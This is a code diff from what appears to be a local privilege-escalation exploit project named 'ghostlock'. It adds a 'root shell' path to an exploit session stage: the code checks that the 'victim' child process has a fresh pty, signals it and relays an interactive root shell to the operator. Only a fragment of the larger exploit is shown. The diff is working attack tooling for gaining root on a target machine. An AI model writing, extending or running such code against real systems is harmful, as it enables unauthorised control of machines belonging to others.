@@ -11,6 +11,7 @@
 #include "route/route_api.hpp"
 #include "session/exploit_session.hpp"
 #include "session/handoff_probe.hpp"
+#include "session/victim_process.hpp"
 
 #include <unistd.h>
 
@@ -48,6 +49,13 @@ namespace ghostlock::session::frontend {
             pr_error("w2 never rooted a child\n");
             return StageResult::Failed;
         }
+        /* Root-shell debug arm: a live victim has a fresh pty pair; a parked
+         * child was spawned without one (its slave is closed when parked). */
+        const bool root_shell = pipes.pty_master.valid();
+        if (root_shell && !child_alive) {
+            pr_error("root shell: final child is parked (no tty); reboot and retry\n");
+            return StageResult::Failed;
+        }
         if (child_alive) {
             errno = 0;
             const ssize_t sent = write(pipes.cmd_write.get(), "G", 1);
@@ -68,6 +76,18 @@ namespace ghostlock::session::frontend {
             pr_warning("skipping late-load: child died during W3\n");
         }
         pipes.uid_read.reset();
+
+        if (root_shell) {
+            const int32_t relay_rc = victim::run_root_shell_relay(pipes);
+            pipes.pty_master.reset();
+            attack::timer_mark("root shell complete");
+            if (relay_rc != 0) {
+                pr_error("root shell: relay failed\n");
+                return StageResult::Failed;
+            }
+            pr_success("root shell ended\n");
+            return StageResult::Done;
+        }
 
         HandoffPollPolicy handoff_policy;
         handoff_policy.module_poll_attempts =
